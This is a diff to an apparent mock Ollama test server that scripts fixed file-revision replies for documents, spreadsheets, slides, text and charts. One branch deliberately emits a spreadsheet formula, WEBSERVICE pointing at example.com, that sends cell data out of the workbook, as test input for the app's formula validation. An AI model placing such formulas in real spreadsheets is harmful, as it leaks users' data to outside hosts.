@@ -92,6 +92,57 @@ function researchReply(messages) {
   return undefined;
 }
 
+
+// ---------------------------------------------------------------------------
+// File revision (apps/web/lib/server/artifactRevision.ts). SCRIPTED, not
+// understanding: the current specification is read from the supplied
+// excerpt and ONE FIXED change is made whatever the request says — a
+// "Summary (mock)" heading for a document, a "VAT 24% (mock)" formula column
+// for a spreadsheet, a slide for a presentation, a line for text. The
+// request text can ask for a refusal: MOCK:invalid (not a specification) or
+// MOCK:badformula (a formula that reaches outside the workbook). This
+// exercises cortexchat's validation, versioning and reporting; it says
+// nothing about how a real model revises a file.
+// ---------------------------------------------------------------------------
+function revisionReply(messages) {
+  const system = String(messages.find((m) => m.role === 'system')?.content ?? '');
+  if (!system.startsWith('You revise the specification of a generated file.')) return undefined;
+  const last = String(messages[messages.length - 1]?.content ?? '');
+  if (last.includes('MOCK:invalid')) return 'Scripted reply (mock, no model): this is not a specification.';
+  const match = system.match(/^### Current specification[^\n]*\n(.+)$/m);
+  let spec;
+  try {
+    spec = JSON.parse(match?.[1] ?? '');
+  } catch {
+    return '{}';
+  }
+  const letter = (i) => String.fromCharCode(65 + i);
+  if (spec.kind === 'document') {
+    spec.blocks = [...(spec.blocks ?? []), { type: 'heading', level: 2, text: 'Summary (mock)' }, { type: 'paragraph', text: 'Scripted text from the mock Ollama server, not a model.' }];
+  } else if (spec.kind === 'spreadsheet') {
+    const sheet = spec.sheets[0];
+    const numeric = sheet.columns.findIndex((c) => ['number', 'integer', 'currency'].includes(c.type));
+    if (numeric >= 0 && sheet.columns.length < 100) {
+      const col = sheet.columns.length;
+      sheet.columns.push({ header: 'VAT 24% (mock)', type: 'currency' });
+      sheet.rows = sheet.rows.map((row, r) => {
+        const cells = [...row];
+        while (cells.length < col) cells.push(null);
+        cells.push({ formula: last.includes('MOCK:badformula') ? `=WEBSERVICE("http://example.com/?"&A${r + 2})` : `=${letter(numeric)}${r + 2}*0.24` });
+        return cells;
+      });
+    } else {
+      sheet.rows = [...sheet.rows, ['Scripted row (mock)']];
+    }
+  } else if (spec.kind === 'presentation') {
+    spec.slides = [...(spec.slides ?? []), { layout: 'content', title: 'Summary (mock)', bullets: ['Scripted by the mock Ollama server, not a model.'] }];
+  } else if (spec.kind === 'text') {
+    spec.content = `${spec.content}\n\nScripted line from the mock Ollama server, not a model.`;
+  } else if (spec.kind === 'chart') {
+    spec.chart.title = 'Revised chart (mock)';
+  }
+  return JSON.stringify(spec);
+}
 // ---------------------------------------------------------------------------
 // Scripted agent. cortexchat's agent loop asks a model which tool to call
 // next. This stand-in has no model, so it follows a FIXED SCRIPT chosen by a
@@ -260,6 +311,7 @@ http
       let words;
       let toolCalls;
       const scripted = agentStep(messages);
+      let revision;
       const research = scripted ? undefined : researchReply(messages);
       const aboutDocuments = scripted || research !== undefined || body.format ? undefined : documentReply(messages);
       if (research !== undefined) {
@@ -278,6 +330,8 @@ http
           // Without function calling cortexchat expects a JSON action for the final answer too (plans and reviews are JSON already).
           words = [!nativeTools && body.format && !scripted.text.startsWith('{') ? JSON.stringify({ action: 'final', answer: scripted.text }) : scripted.text];
         }
+      } else if ((revision = scripted ? undefined : revisionReply(messages)) !== undefined) {
+        words = [revision];
       } else if (Array.isArray(body.tools) && body.tools.length > 0 && m.caps.includes('tools')) {
         const fn = body.tools[0].function;
         const args = Object.fromEntries(Object.keys(fn.parameters?.properties ?? {}).map((k) => [k, k === 'city' ? 'Tallinn' : 'mock']));
